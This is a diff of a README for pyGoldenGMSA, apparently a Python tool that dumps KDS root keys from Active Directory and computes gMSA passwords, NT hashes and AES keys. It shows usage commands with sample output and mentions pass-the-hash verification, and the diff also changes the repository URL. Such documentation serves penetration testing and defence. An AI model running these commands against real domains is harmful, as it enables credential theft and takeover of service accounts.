@@ -19,10 +19,10 @@ The original C# tool relies on Windows' `kdscli.dll` via P/Invoke. This project 
 
 ```bash
 # Install as a standalone tool (recommended)
-uv tool install git+https://github.com/felixbillieres/pyGoldenGMSA.git
+uv tool install git+https://github.com/investigato/pyGoldenGMSA.git
 
 # Or from a local clone
-git clone https://github.com/felixbillieres/pyGoldenGMSA.git
+git clone https://github.com/investigato/pyGoldenGMSA.git
 cd pyGoldenGMSA
 uv tool install .
 
@@ -42,11 +42,9 @@ sudo apt install libkrb5-dev
 
 All commands follow the same pattern: **`pygoldengmsa <command> [positional args] [flags]`** — the command always comes first, positional arguments (like SID) come next, and all flags (authentication, domain, etc.) come last.
 
-```
+```bash
 pygoldengmsa <command> [positional] [flags]
 ```
-
-https://github.com/user-attachments/assets/7e48ad7b-21eb-4230-bd3c-11f5ccea4abd
 
 ### Authentication
 
@@ -75,7 +73,7 @@ Query a specific gMSA by passing its SID as a positional argument:
 pygoldengmsa gmsainfo S-1-5-21-...-1104 -u 'user@domain.local' -p 'Pass' -d domain.local --dc-ip 10.0.0.1
 ```
 
-```
+```bash
 sAMAccountName:         svc_sql$
 objectSid:              S-1-5-21-...-1104
 rootKeyGuid:            ce084ce9-df54-2fb4-4031-72b0e32860d7
@@ -83,8 +81,6 @@ L0 Index:               363
 L1 Index:               23
 L2 Index:               28
 ```
-
-![Enumerate gMSA Accounts](docs/enumGMSA.png)
 
 ### Dump KDS Root Keys
 
@@ -98,21 +94,17 @@ Dump a specific root key by GUID:
 pygoldengmsa kdsinfo --guid ce084ce9-df54-2fb4-4031-72b0e32860d7 -u 'user@domain.local' -p 'Pass' -d domain.local
 ```
 
-![Dump KDS Root Keys](docs/dumpKDS.png)
-
 ### Compute gMSA Password (Online)
 
 ```bash
 pygoldengmsa compute S-1-5-21-...-1104 -u 'user@domain.local' -p 'Pass' -d domain.local --dc-ip 10.0.0.1
 ```
 
-```
+```bash
 NT Hash:                 1c368c74ef1bcbd4892c95a8d6de0f30
 NT Hash (LM:NT):         aad3b435b51404eeaad3b435b51404ee:1c368c74ef1bcbd4892c95a8d6de0f30
 Password Blob (Base64):  DNcfjC58...
 ```
-
-![Compute gMSA Password (Online)](docs/onlineCompute.png)
 
 ### Compute gMSA Password (Offline)
 
@@ -123,8 +115,6 @@ pygoldengmsa compute S-1-5-21-...-1104 \
     --kdskey 'AQAAAOlMCM5U37Qv...<base64>...' \
     --pwdid 'AQAAAEtEU0sC...<base64>...'
 ```
-
-![Compute gMSA Password (Offline)](docs/offlineCompute.png)
 
 ### Compute gMSA Password with AES Keys (Online or Offline)
 
@@ -145,7 +135,7 @@ pygoldengmsa compute S-1-5-21-...-1104 \
     -u svc_sql$ -d domain.local
 ```
 
-```
+```bash
 NT Hash:                 1c368c74ef1bcbd4892c95a8d6de0f30
 NT Hash (LM:NT):         aad3b435b51404eeaad3b435b51404ee:1c368c74ef1bcbd4892c95a8d6de0f30
 Password Blob (Base64):  DNcfjC58...
@@ -177,7 +167,7 @@ pygoldengmsa compute S-1-5-21-...-1104 \
 
 `--kdskey` accepts either the serialized blob printed by `kdsinfo` ("Base64 blob: ..."), or the raw base64 `msKds-RootKeyData` attribute value (e.g. dumped via bloodyAD). With raw key data the missing `msKds-*` attributes get their standard AD defaults and the root key GUID is taken from the password ID candidates — so the wordlist must be generated with `-g <cn>` of the msKds-ProvRootKey object that protects the gMSA.
 
-```
+```bash
 SID:                    S-1-5-21-...-1104
 Candidates computed:    1024 of 1024 (failed: 0)
 Unique NT hashes:       1024
@@ -198,7 +188,7 @@ pygoldengmsa compute S-1-5-21-...-1104 \
     -u svc_sql$ -d domain.local
 ```
 
-```
+```bash
 SID:                    S-1-5-21-...-1104
 Principal:              domain.local\svc_sql$
 Salt:                   DOMAIN.LOCALhostsvc_sql.domain.local
@@ -222,7 +212,7 @@ pygoldengmsa compute S-1-5-21-...-1104 \
     -u svc_sql$ -d domain.local --dc-ip 10.0.0.1
 ```
 
-```
+```bash
 [*] Verifying 1024 candidate aes256 keys against 10.0.0.1 ...
 [V] Correct candidate found!
 Candidate line:         565 of f06c3c8d-...txt
@@ -243,7 +233,7 @@ Once you have identified the correct gMSA password blob (the "Password Blob (Bas
 pygoldengmsa convert -b 'DNcfjC58...<base64 password blob>...' -u svc_sql$ -d domain.local
 ```
 
-```
+```bash
 domain.local\svc_sql$
 NTLM Hash:              1c368c74ef1bcbd4892c95a8d6de0f30
 AES-256 Key:            8de3f9a1c07b42d6e5a8903f15c2b7d4...
@@ -255,8 +245,6 @@ The keys implement the Kerberos string-to-key function (RFC 3961/3962: PBKDF2-HM
 ### Verify Computed Hash with Pass-the-Hash
 
 The computed NT hash can be verified by using it for authentication:
-
-![Pass-the-Hash Verification](docs/testPassTheHash.png)
 
 ## How It Works
 
